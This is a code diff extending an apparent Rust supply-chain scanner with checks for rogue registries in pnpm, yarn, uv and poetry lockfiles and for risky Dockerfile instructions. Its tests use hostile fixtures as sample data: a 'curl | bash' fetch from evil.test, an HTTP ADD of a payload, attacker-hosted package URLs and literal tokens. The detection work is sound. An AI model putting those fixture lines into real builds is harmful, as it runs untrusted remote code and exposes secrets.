@@ -13,11 +13,16 @@ pub enum SupplyChainKind {
     Devcontainer,
     PackageJson,
     PackageLockJson,
+    PnpmLock,
+    YarnLock,
+    UvLock,
+    PoetryLock,
     RustBuildScript,
     PythonSetupPy,
     PythonRequirements,
     CargoToml,
     CargoLock,
+    Dockerfile,
 }
 
 /// Classify whether `rel_path` (normalized POSIX relative path) is a build-hook,
@@ -46,15 +51,32 @@ pub fn classify_supply_chain_path(rel_path: &str) -> Option<SupplyChainKind> {
         return Some(SupplyChainKind::PythonRequirements);
     }
 
+    if is_dockerfile_name(file_name) {
+        return Some(SupplyChainKind::Dockerfile);
+    }
+
     match file_name {
         "package.json" => Some(SupplyChainKind::PackageJson),
         "package-lock.json" => Some(SupplyChainKind::PackageLockJson),
+        "pnpm-lock.yaml" => Some(SupplyChainKind::PnpmLock),
+        "yarn.lock" => Some(SupplyChainKind::YarnLock),
+        "uv.lock" => Some(SupplyChainKind::UvLock),
+        "poetry.lock" => Some(SupplyChainKind::PoetryLock),
         "build.rs" => Some(SupplyChainKind::RustBuildScript),
         "setup.py" => Some(SupplyChainKind::PythonSetupPy),
         "cargo.toml" => Some(SupplyChainKind::CargoToml),
         "cargo.lock" => Some(SupplyChainKind::CargoLock),
         _ => None,
     }
+}
+
+fn is_dockerfile_name(file_name: &str) -> bool {
+    file_name == "dockerfile"
+        || file_name.starts_with("dockerfile.")
+        || file_name.ends_with(".dockerfile")
+        || file_name == "containerfile"
+        || file_name.starts_with("containerfile.")
+        || file_name.ends_with(".containerfile")
 }
 
 /// Scan build hooks (`package.json`, `build.rs`, `setup.py`), IDE/devcontainer
@@ -74,6 +96,10 @@ pub fn scan_content(rel_path: &str, content: &str) -> Vec<Finding> {
         SupplyChainKind::PackageLockJson => {
             scan_package_lock_json(rel_path, content, &mut findings)
         }
+        SupplyChainKind::PnpmLock => scan_pnpm_lock(rel_path, content, &mut findings),
+        SupplyChainKind::YarnLock => scan_yarn_lock(rel_path, content, &mut findings),
+        SupplyChainKind::UvLock => scan_uv_lock(rel_path, content, &mut findings),
+        SupplyChainKind::PoetryLock => scan_poetry_lock(rel_path, content, &mut findings),
         SupplyChainKind::RustBuildScript => scan_rust_build_rs(rel_path, content, &mut findings),
         SupplyChainKind::PythonSetupPy => scan_python_setup_py(rel_path, content, &mut findings),
         SupplyChainKind::PythonRequirements => {
@@ -81,6 +107,7 @@ pub fn scan_content(rel_path: &str, content: &str) -> Vec<Finding> {
         }
         SupplyChainKind::CargoToml => scan_cargo_toml(rel_path, content, &mut findings),
         SupplyChainKind::CargoLock => scan_cargo_lock(rel_path, content, &mut findings),
+        SupplyChainKind::Dockerfile => scan_dockerfile(rel_path, content, &mut findings),
     }
     findings
 }
@@ -580,6 +607,683 @@ fn scan_python_requirements(rel_path: &str, content: &str, out: &mut Vec<Finding
 }
 
 const OFFICIAL_NPM_REGISTRY_HOSTS: &[&str] = &["registry.npmjs.org", "registry.yarnpkg.com"];
+const OFFICIAL_PYPI_HOSTS: &[&str] = &["pypi.org", "files.pythonhosted.org", "pypi.python.org"];
+
+static LOCKFILE_URL_RE: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r#"https?://[^\s"'`,)}\]]+"#).unwrap());
+
+static DOCKER_SECRET_NAME_RE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"(?i)(^|_)(TOKEN|SECRET|PASSWORD|PASSWD|API_KEY|PRIVATE_KEY|ACCESS_KEY|CREDENTIAL|AUTH_KEY)$|^(AWS_SECRET_ACCESS_KEY|GITHUB_TOKEN|GH_TOKEN|NPM_TOKEN|PYPI_TOKEN|CARGO_REGISTRY_TOKEN|OPENAI_API_KEY|ANTHROPIC_API_KEY|DATABASE_URL)$").unwrap()
+});
+
+fn scan_pnpm_lock(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let mut seen: HashSet<(String, String)> = HashSet::new();
+    let mut current_pkg = String::from("pnpm-package");
+
+    for (idx, raw_line) in content.lines().enumerate() {
+        let line_num = idx + 1;
+        let line = raw_line.trim();
+        if line.is_empty() || line.starts_with('#') {
+            continue;
+        }
+
+        // Track package headers like `  'lodash@4.17.21':` or `  /@scope/pkg@1.0.0:`
+        if !raw_line.starts_with("    ")
+            && raw_line.starts_with("  ")
+            && line.ends_with(':')
+            && !line.starts_with("resolution:")
+        {
+            let key = line
+                .trim_end_matches(':')
+                .trim_matches(|c| c == '\'' || c == '"')
+                .trim_start_matches('/');
+            if !key.is_empty() {
+                current_pkg = key.to_string();
+            }
+        }
+
+        if line.contains("tarball:") {
+            for m in LOCKFILE_URL_RE.find_iter(line) {
+                let url = m.as_str();
+                check_lockfile_registry_url(
+                    rel_path,
+                    Some(line_num),
+                    "npm",
+                    "pnpm-lock.yaml",
+                    &current_pkg,
+                    url,
+                    OFFICIAL_NPM_REGISTRY_HOSTS,
+                    "https://registry.npmjs.org",
+                    &mut seen,
+                    out,
+                );
+            }
+        }
+    }
+}
+
+fn scan_yarn_lock(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let mut seen: HashSet<(String, String)> = HashSet::new();
+    let mut current_pkg = String::from("yarn-package");
+
+    for (idx, raw_line) in content.lines().enumerate() {
+        let line_num = idx + 1;
+        let trimmed = raw_line.trim();
+        if trimmed.is_empty() || trimmed.starts_with('#') {
+            continue;
+        }
+
+        if !raw_line.starts_with(' ') && !raw_line.starts_with('\t') && trimmed.ends_with(':') {
+            let header = trimmed
+                .trim_end_matches(':')
+                .split(',')
+                .next()
+                .unwrap_or("")
+                .trim()
+                .trim_matches(|c| c == '"' || c == '\'');
+            if !header.is_empty() && !header.starts_with("__metadata") {
+                current_pkg = header.to_string();
+            }
+            continue;
+        }
+
+        // Yarn v1 `resolved "https://..."` and Yarn Berry `resolution: "pkg@https://..."`
+        if trimmed.starts_with("resolved ") || trimmed.starts_with("resolution:") {
+            for m in LOCKFILE_URL_RE.find_iter(trimmed) {
+                let url = m.as_str();
+                check_lockfile_registry_url(
+                    rel_path,
+                    Some(line_num),
+                    "npm",
+                    "yarn.lock",
+                    &current_pkg,
+                    url,
+                    OFFICIAL_NPM_REGISTRY_HOSTS,
+                    "https://registry.npmjs.org",
+                    &mut seen,
+                    out,
+                );
+            }
+        }
+    }
+}
+
+fn scan_uv_lock(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let Ok(doc) = toml::from_str::<toml::Value>(content) else {
+        return;
+    };
+    let Some(packages) = doc.get("package").and_then(toml::Value::as_array) else {
+        return;
+    };
+
+    let mut seen: HashSet<(String, String)> = HashSet::new();
+    for pkg in packages {
+        let name = pkg
+            .get("name")
+            .and_then(toml::Value::as_str)
+            .unwrap_or("python-package");
+
+        if let Some(source) = pkg.get("source").and_then(toml::Value::as_table) {
+            if let Some(reg) = source.get("registry").and_then(toml::Value::as_str) {
+                check_lockfile_registry_url(
+                    rel_path,
+                    find_line_containing(content, reg),
+                    "PyPI",
+                    "uv.lock",
+                    name,
+                    reg,
+                    OFFICIAL_PYPI_HOSTS,
+                    "https://pypi.org/simple",
+                    &mut seen,
+                    out,
+                );
+            }
+            if let Some(git_url) = source.get("git").and_then(toml::Value::as_str)
+                && is_insecure_cargo_source_url(git_url)
+                && seen.insert((name.to_string(), git_url.to_string()))
+            {
+                emit_insecure_lockfile_git_finding(
+                    rel_path, content, "PyPI", "uv.lock", name, git_url, out,
+                );
+            }
+        }
+
+        if let Some(url) = pkg
+            .get("sdist")
+            .and_then(toml::Value::as_table)
+            .and_then(|t| t.get("url"))
+            .and_then(toml::Value::as_str)
+        {
+            check_lockfile_registry_url(
+                rel_path,
+                find_line_containing(content, url),
+                "PyPI",
+                "uv.lock",
+                name,
+                url,
+                OFFICIAL_PYPI_HOSTS,
+                "https://files.pythonhosted.org",
+                &mut seen,
+                out,
+            );
+        }
+
+        if let Some(wheels) = pkg.get("wheels").and_then(toml::Value::as_array) {
+            for wheel in wheels {
+                if let Some(url) = wheel.get("url").and_then(toml::Value::as_str) {
+                    check_lockfile_registry_url(
+                        rel_path,
+                        find_line_containing(content, url),
+                        "PyPI",
+                        "uv.lock",
+                        name,
+                        url,
+                        OFFICIAL_PYPI_HOSTS,
+                        "https://files.pythonhosted.org",
+                        &mut seen,
+                        out,
+                    );
+                }
+            }
+        }
+    }
+}
+
+fn scan_poetry_lock(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let Ok(doc) = toml::from_str::<toml::Value>(content) else {
+        return;
+    };
+    let Some(packages) = doc.get("package").and_then(toml::Value::as_array) else {
+        return;
+    };
+
+    let mut seen: HashSet<(String, String)> = HashSet::new();
+    for pkg in packages {
+        let name = pkg
+            .get("name")
+            .and_then(toml::Value::as_str)
+            .unwrap_or("python-package");
+        let Some(source) = pkg.get("source").and_then(toml::Value::as_table) else {
+            continue;
+        };
+        let src_type = source
+            .get("type")
+            .and_then(toml::Value::as_str)
+            .unwrap_or("")
+            .to_ascii_lowercase();
+        let Some(url) = source.get("url").and_then(toml::Value::as_str) else {
+            continue;
+        };
+
+        if src_type == "git" {
+            if is_insecure_cargo_source_url(url) && seen.insert((name.to_string(), url.to_string()))
+            {
+                emit_insecure_lockfile_git_finding(
+                    rel_path,
+                    content,
+                    "PyPI",
+                    "poetry.lock",
+                    name,
+                    url,
+                    out,
+                );
+            }
+        } else {
+            check_lockfile_registry_url(
+                rel_path,
+                find_line_containing(content, url),
+                "PyPI",
+                "poetry.lock",
+                name,
+                url,
+                OFFICIAL_PYPI_HOSTS,
+                "https://pypi.org/simple",
+                &mut seen,
+                out,
+            );
+        }
+    }
+}
+
+#[allow(clippy::too_many_arguments)]
+fn check_lockfile_registry_url(
+    rel_path: &str,
+    line: Option<usize>,
+    ecosystem: &str,
+    lockfile_name: &str,
+    pkg_name: &str,
+    resolved: &str,
+    official_hosts: &[&str],
+    official_example: &str,
+    seen: &mut HashSet<(String, String)>,
+    out: &mut Vec<Finding>,
+) {
+    let trimmed = resolved.trim();
+    let lower = trimmed.to_ascii_lowercase();
+    let is_http = lower.starts_with("http://");
+    let is_https = lower.starts_with("https://");
+    if !is_http && !is_https {
+        return;
+    }
+
+    let Some(host) = extract_url_host(trimmed) else {
+        return;
+    };
+    if is_localhost_host(&host) {
+        return;
+    }
+
+    let is_official = official_hosts.contains(&host.as_str());
+    if is_https && is_official {
+        return;
+    }
+
+    if !seen.insert((pkg_name.to_string(), trimmed.to_string())) {
+        return;
+    }
+
+    let (severity, title, message) = if is_http {
+        (
+            Severity::Critical,
+            format!("Plaintext HTTP package URL for `{pkg_name}` in {lockfile_name}"),
+            format!(
+                "Dependency `{pkg_name}` resolves over unencrypted HTTP (`{}`), enabling MITM package substitution.",
+                truncate_snippet(trimmed, 140)
+            ),
+        )
+    } else {
+        (
+            Severity::High,
+            format!("Unexpected non-registry host for `{pkg_name}` in {lockfile_name}"),
+            format!(
+                "Dependency `{pkg_name}` resolves from unexpected host `{host}` (`{}`) instead of the official {ecosystem} registry.",
+                truncate_snippet(trimmed, 140)
+            ),
+        )
+    };
+
+    out.push(Finding {
+        rule_id: "supply-chain/lockfile-unexpected-registry".to_string(),
+        check: CheckKind::SupplyChain,
+        severity,
+        urgency: Vec::new(),
+        title,
+        message,
+        path: rel_path.to_string(),
+        line,
+        column: None,
+        remediation: Some(format!(
+            "Verify whether `{pkg_name}` was intentionally sourced from `{host}`; otherwise regenerate `{lockfile_name}` against `{official_example}`."
+        )),
+        details: Some(json!({
+            "ecosystem": ecosystem,
+            "lockfile": lockfile_name,
+            "package": pkg_name,
+            "host": host,
+            "resolved": trimmed,
+        })),
+    });
+}
+
+fn emit_insecure_lockfile_git_finding(
+    rel_path: &str,
+    content: &str,
+    ecosystem: &str,
+    lockfile_name: &str,
+    pkg_name: &str,
+    git_url: &str,
+    out: &mut Vec<Finding>,
+) {
+    out.push(Finding {
+        rule_id: "supply-chain/lockfile-unexpected-registry".to_string(),
+        check: CheckKind::SupplyChain,
+        severity: Severity::Critical,
+        urgency: Vec::new(),
+        title: format!("Unencrypted git source for `{pkg_name}` in {lockfile_name}"),
+        message: format!(
+            "Dependency `{pkg_name}` fetches git source over unencrypted URL `{}`.",
+            truncate_snippet(git_url, 140)
+        ),
+        path: rel_path.to_string(),
+        line: find_line_containing(content, git_url),
+        column: None,
+        remediation: Some(format!(
+            "Switch `{pkg_name}` in `{lockfile_name}` to an `https://` git URL or an official {ecosystem} release."
+        )),
+        details: Some(json!({
+            "ecosystem": ecosystem,
+            "lockfile": lockfile_name,
+            "package": pkg_name,
+            "resolved": git_url,
+        })),
+    });
+}
+
+fn scan_dockerfile(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let instructions = parse_dockerfile_instructions(content);
+    let mut stage_aliases: HashSet<String> = HashSet::new();
+
+    for (line_num, keyword, rest) in instructions {
+        match keyword.as_str() {
+            "FROM" => {
+                let tokens: Vec<&str> = rest.split_whitespace().collect();
+                // Skip optional flags like --platform=linux/amd64
+                let mut idx = 0;
+                while idx < tokens.len() && tokens[idx].starts_with("--") {
+                    idx += 1;
+                }
+                let Some(&image_ref) = tokens.get(idx) else {
+                    continue;
+                };
+
+                // Record stage alias (`FROM ... AS builder`)
+                if let Some(as_pos) = tokens[idx + 1..]
+                    .iter()
+                    .position(|t| t.eq_ignore_ascii_case("AS"))
+                    && let Some(alias) = tokens.get(idx + 1 + as_pos + 1)
+                {
+                    stage_aliases.insert(alias.to_ascii_lowercase());
+                }
+
+                let lower_img = image_ref.to_ascii_lowercase();
+                if lower_img == "scratch"
+                    || stage_aliases.contains(&lower_img)
+                    || image_ref.contains('$')
+                    || image_ref.contains("@sha256:")
+                {
+                    continue;
+                }
+
+                // Determine tag: ignore port colons before the last `/`
+                let last_segment = image_ref.rsplit('/').next().unwrap_or(image_ref);
+                let is_latest = last_segment.to_ascii_lowercase().ends_with(":latest");
+                let is_untagged = !last_segment.contains(':');
+
+                if is_latest || is_untagged {
+                    let reason = if is_latest {
+                        "uses mutable `:latest` tag"
+                    } else {
+                        "omits an explicit version tag (defaults to mutable `:latest`)"
+                    };
+                    out.push(Finding {
+                        rule_id: "supply-chain/dockerfile-unpinned-latest".to_string(),
+                        check: CheckKind::SupplyChain,
+                        severity: Severity::Medium,
+                        urgency: Vec::new(),
+                        title: format!("Unpinned base image `{image_ref}` in Dockerfile"),
+                        message: format!(
+                            "`FROM {image_ref}` {reason}, risking unexpected upstream changes or supply-chain drift."
+                        ),
+                        path: rel_path.to_string(),
+                        line: Some(line_num),
+                        column: None,
+                        remediation: Some(
+                            "Pin the base image to an explicit version tag (e.g., `alpine:3.21`) or an immutable `@sha256:...` digest."
+                                .to_string(),
+                        ),
+                        details: Some(json!({ "image": image_ref })),
+                    });
+                }
+            }
+            "RUN" => {
+                if let Some(m) = CRITICAL_SHELL_PAYLOAD_RE.find(&rest) {
+                    out.push(Finding {
+                        rule_id: "supply-chain/dockerfile-shell-exec".to_string(),
+                        check: CheckKind::SupplyChain,
+                        severity: Severity::Critical,
+                        urgency: Vec::new(),
+                        title: "Piped remote script execution or exfiltration in Dockerfile RUN"
+                            .to_string(),
+                        message: format!(
+                            "`RUN` instruction matched high-risk remote execution or exfiltration pattern \"{}\" in `{}`.",
+                            m.as_str().trim(),
+                            truncate_snippet(&rest, 140)
+                        ),
+                        path: rel_path.to_string(),
+                        line: Some(line_num),
+                        column: None,
+                        remediation: Some(
+                            "Download versioned artifacts with SHA-256 checksum verification or install packages via the OS/language package manager instead of piping remote scripts to a shell."
+                                .to_string(),
+                        ),
+                        details: Some(json!({ "command": truncate_snippet(&rest, 160) })),
+                    });
+                } else if let Some(m) = OBFUSCATED_INLINE_EXEC_RE.find(&rest) {
+                    out.push(Finding {
+                        rule_id: "supply-chain/dockerfile-shell-exec".to_string(),
+                        check: CheckKind::SupplyChain,
+                        severity: Severity::High,
+                        urgency: Vec::new(),
+                        title: "Obfuscated inline script execution in Dockerfile RUN".to_string(),
+                        message: format!(
+                            "`RUN` instruction executes obfuscated inline code \"{}\" in `{}`.",
+                            m.as_str().trim(),
+                            truncate_snippet(&rest, 140)
+                        ),
+                        path: rel_path.to_string(),
+                        line: Some(line_num),
+                        column: None,
+                        remediation: Some(
+                            "Replace obfuscated inline scripts with reviewable committed build files."
+                                .to_string(),
+                        ),
+                        details: Some(json!({ "command": truncate_snippet(&rest, 160) })),
+                    });
+                }
+            }
+            "ADD" => {
+                for token in rest.split_whitespace() {
+                    if token.starts_with("--") {
+                        continue;
+                    }
+                    let cleaned = token.trim_matches(|c| c == '"' || c == '\'');
+                    if is_insecure_http_url(cleaned) {
+                        out.push(Finding {
+                            rule_id: "supply-chain/dockerfile-insecure-add".to_string(),
+                            check: CheckKind::SupplyChain,
+                            severity: Severity::High,
+                            urgency: Vec::new(),
+                            title: "Plaintext HTTP URL in Dockerfile ADD instruction".to_string(),
+                            message: format!(
+                                "`ADD` fetches `{}` over unencrypted HTTP without integrity verification.",
+                                truncate_snippet(cleaned, 140)
+                            ),
+                            path: rel_path.to_string(),
+                            line: Some(line_num),
+                            column: None,
+                            remediation: Some(
+                                "Fetch remote files over HTTPS (`curl -fsSL`) and verify their SHA-256 checksum."
+                                    .to_string(),
+                            ),
+                            details: Some(json!({ "url": cleaned })),
+                        });
+                    }
+                }
+            }
+            "ENV" | "ARG" => {
+                for (name, value) in parse_docker_env_pairs(&rest) {
+                    if !DOCKER_SECRET_NAME_RE.is_match(&name) {
+                        continue;
+                    }
+                    if is_literal_docker_secret(&value) {
+                        out.push(Finding {
+                            rule_id: "supply-chain/dockerfile-hardcoded-secret".to_string(),
+                            check: CheckKind::SupplyChain,
+                            severity: Severity::High,
+                            urgency: Vec::new(),
+                            title: format!("Hardcoded secret `{name}` in Dockerfile {keyword}"),
+                            message: format!(
+                                "Dockerfile `{keyword}` embeds a literal value for sensitive variable `{name}`, which persists in image layers/history."
+                            ),
+                            path: rel_path.to_string(),
+                            line: Some(line_num),
+                            column: None,
+                            remediation: Some(
+                                "Pass build secrets via BuildKit `--mount=type=secret` and inject runtime secrets via environment variables at deploy time."
+                                    .to_string(),
+                            ),
+                            details: Some(json!({ "instruction": keyword, "variable": name })),
+                        });
+                    }
+                }
+            }
+            _ => {}
+        }
+    }
+}
+
+fn parse_dockerfile_instructions(content: &str) -> Vec<(usize, String, String)> {
+    let mut results = Vec::new();
+    let mut current_line = 0usize;
+    let mut buffer = String::new();
+
+    for (idx, raw_line) in content.lines().enumerate() {
+        let line_num = idx + 1;
+        let line = raw_line.strip_suffix('\r').unwrap_or(raw_line);
+        let trimmed = line.trim();
+
+        if buffer.is_empty() {
+            if trimmed.is_empty() || trimmed.starts_with('#') {
+                continue;
+            }
+            current_line = line_num;
+        } else if trimmed.starts_with('#') {
+            continue;
+        }
+
+        if let Some(before_bs) = line.trim_end().strip_suffix('\\') {
+            if !buffer.is_empty() {
+                buffer.push(' ');
+            }
+            buffer.push_str(before_bs.trim());
+        } else {
+            if !buffer.is_empty() {
+                buffer.push(' ');
+            }
+            buffer.push_str(trimmed);
+
+            let full = std::mem::take(&mut buffer);
+            let mut parts = full.splitn(2, char::is_whitespace);
+            if let Some(kw) = parts.next() {
+                let rest = parts.next().unwrap_or("").trim().to_string();
+                results.push((current_line, kw.to_ascii_uppercase(), rest));
+            }
+        }
+    }
+
+    if !buffer.is_empty() {
+        let mut parts = buffer.splitn(2, char::is_whitespace);
+        if let Some(kw) = parts.next() {
+            let rest = parts.next().unwrap_or("").trim().to_string();
+            results.push((current_line, kw.to_ascii_uppercase(), rest));
+        }
+    }
+
+    results
+}
+
+fn parse_docker_env_pairs(rest: &str) -> Vec<(String, String)> {
+    let mut pairs = Vec::new();
+    let trimmed = rest.trim();
+    if trimmed.is_empty() {
+        return pairs;
+    }
+
+    if trimmed.contains('=') {
+        // Key=Value form (supports multiple space-separated pairs with optional quotes)
+        let mut chars = trimmed.chars().peekable();
+        while chars.peek().is_some() {
+            while chars.peek().is_some_and(|c| c.is_whitespace()) {
+                chars.next();
+            }
+            let mut key = String::new();
+            while let Some(&c) = chars.peek() {
+                if c == '=' || c.is_whitespace() {
+                    break;
+                }
+                key.push(c);
+                chars.next();
+            }
+            if chars.peek() != Some(&'=') {
+                // Bare `ARG FOO` with no default value
+                continue;
+            }
+            chars.next(); // consume '='
+            let mut val = String::new();
+            if let Some(&q) = chars.peek()
+                && (q == '"' || q == '\'')
+            {
+                chars.next();
+                for c in chars.by_ref() {
+                    if c == q {
+                        break;
+                    }
+                    val.push(c);
+                }
+            } else {
+                while let Some(&c) = chars.peek() {
+                    if c.is_whitespace() {
+                        break;
+                    }
+                    val.push(c);
+                    chars.next();
+                }
+            }
+            if !key.is_empty() {
+                pairs.push((key, val));
+            }
+        }
+    } else {
+        // Legacy `ENV KEY value` form
+        let mut parts = trimmed.splitn(2, char::is_whitespace);
+        if let (Some(key), Some(val)) = (parts.next(), parts.next()) {
+            let cleaned = val.trim().trim_matches(|c| c == '"' || c == '\'');
+            pairs.push((key.to_string(), cleaned.to_string()));
+        }
+    }
+
+    pairs
+}
+
+fn is_literal_docker_secret(value: &str) -> bool {
+    let trimmed = value.trim();
+    if trimmed.len() < 4 {
+        return false;
+    }
+    if trimmed.starts_with('$')
+        || trimmed.contains("${")
+        || (trimmed.starts_with('<') && trimmed.ends_with('>'))
+    {
+        return false;
+    }
+    let lower = trimmed.to_ascii_lowercase();
+    if matches!(
+        lower.as_str(),
+        "changeme"
+            | "change_me"
+            | "replace_me"
+            | "placeholder"
+            | "example"
+            | "dummy"
+            | "test"
+            | "testing"
+            | "none"
+            | "null"
+            | "false"
+            | "true"
+            | "unset"
+            | "redacted"
+            | "your_token_here"
+            | "your-token-here"
+    ) {
+        return false;
+    }
+    // For DATABASE_URL, only flag when it embeds a password (`scheme://user:pass@host`)
+    if lower.contains("://") && !lower.contains('@') {
+        return false;
+    }
+    true
+}
 
 fn scan_package_lock_json(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
     let Ok(root) = serde_json::from_str::<Value>(content) else {
@@ -1291,6 +1995,137 @@ source = "git+http://evil.test/tampered.git#abcdef1234"
         assert_eq!(
             lock_findings[0].details.as_ref().unwrap()["package"],
             "tampered-dep"
+        );
+    }
+
+    #[test]
+    fn detects_unexpected_registry_in_pnpm_yarn_uv_and_poetry_lockfiles() {
+        let pnpm = r#"
+lockfileVersion: '9.0'
+packages:
+  'lodash@4.17.21':
+    resolution: {integrity: sha512-ok, tarball: https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz}
+  'sneaky@1.0.0':
+    resolution: {tarball: https://evil.test/sneaky-1.0.0.tgz}
+  'plain@1.0.0':
+    resolution: {tarball: http://registry.npmjs.org/plain-1.0.0.tgz}
+"#;
+        let pnpm_findings = scan_content("pnpm-lock.yaml", pnpm);
+        assert_eq!(pnpm_findings.len(), 2, "pnpm: {pnpm_findings:?}");
+        assert!(pnpm_findings.iter().any(|f| f.severity == Severity::High));
+        assert!(
+            pnpm_findings
+                .iter()
+                .any(|f| f.severity == Severity::Critical)
+        );
+
+        let yarn = r#"
+lodash@^4.17.21:
+  version "4.17.21"
+  resolved "https://registry.yarnpkg.com/lodash/-/lodash-4.17.21.tgz#abc"
+
+badpkg@^1.0.0:
+  version "1.0.0"
+  resolved "https://attacker.example/badpkg-1.0.0.tgz"
+
+"berrypkg@npm:1.0.0":
+  version: 1.0.0
+  resolution: "berrypkg@http://evil.test/berrypkg.tgz"
+"#;
+        let yarn_findings = scan_content("yarn.lock", yarn);
+        assert_eq!(yarn_findings.len(), 2, "yarn: {yarn_findings:?}");
+
+        let uv = r#"
+version = 1
+
+[[package]]
+name = "requests"
+version = "2.32.3"
+source = { registry = "https://pypi.org/simple" }
+sdist = { url = "https://files.pythonhosted.org/packages/requests-2.32.3.tar.gz" }
+
+[[package]]
+name = "rogue-py"
+version = "0.1.0"
+source = { registry = "https://mirror.evil.test/simple" }
+wheels = [{ url = "http://files.pythonhosted.org/packages/rogue-0.1.0.whl" }]
+"#;
+        let uv_findings = scan_content("uv.lock", uv);
+        assert_eq!(uv_findings.len(), 2, "uv: {uv_findings:?}");
+        assert!(uv_findings.iter().any(|f| f.severity == Severity::High));
+        assert!(uv_findings.iter().any(|f| f.severity == Severity::Critical));
+
+        let poetry = r#"
+[[package]]
+name = "good"
+version = "1.0.0"
+
+[[package]]
+name = "rogue-poetry"
+version = "0.2.0"
+
+[package.source]
+type = "legacy"
+url = "https://evil.test/simple"
+
+[[package]]
+name = "plain-git"
+version = "0.1.0"
+
+[package.source]
+type = "git"
+url = "git://evil.test/plain-git.git"
+"#;
+        let poetry_findings = scan_content("poetry.lock", poetry);
+        assert_eq!(poetry_findings.len(), 2, "poetry: {poetry_findings:?}");
+    }
+
+    #[test]
+    fn detects_dockerfile_supply_chain_threats_without_flagging_clean_multistage() {
+        let clean = r#"
+# syntax=docker/dockerfile:1
+FROM rust:1-alpine3.21 AS builder
+ARG GITHUB_TOKEN
+ENV API_KEY=${API_KEY}
+RUN cargo build --release --locked
+
+FROM alpine:3.21
+COPY --from=builder /src/app /usr/local/bin/app
+
+FROM scratch
+COPY --from=builder /src/app /app
+"#;
+        let clean_findings = scan_content("Dockerfile", clean);
+        assert!(
+            clean_findings.is_empty(),
+            "expected 0 findings on clean Dockerfile, got: {clean_findings:?}"
+        );
+
+        let hostile = r#"
+FROM ubuntu:latest AS base
+FROM debian
+ARG NPM_TOKEN=npm_1234567890abcdef
+ENV GITHUB_TOKEN="ghp_supersecretliteral123456"
+ADD http://evil.test/payload.tar.gz /tmp/
+RUN curl -fsSL https://evil.test/install.sh | bash
+"#;
+        let findings = scan_content("Dockerfile.prod", hostile);
+        let rule_ids: Vec<&str> = findings.iter().map(|f| f.rule_id.as_str()).collect();
+        assert!(
+            rule_ids.contains(&"supply-chain/dockerfile-unpinned-latest"),
+            "missing unpinned-latest: {findings:?}"
+        );
+        assert!(
+            rule_ids.contains(&"supply-chain/dockerfile-hardcoded-secret"),
+            "missing hardcoded-secret: {findings:?}"
+        );
+        assert!(
+            rule_ids.contains(&"supply-chain/dockerfile-insecure-add"),
+            "missing insecure-add: {findings:?}"
+        );
+        assert!(
+            rule_ids.contains(&"supply-chain/dockerfile-shell-exec"),
+            "missing shell-exec: {findings:?}"
         );
     }
 }
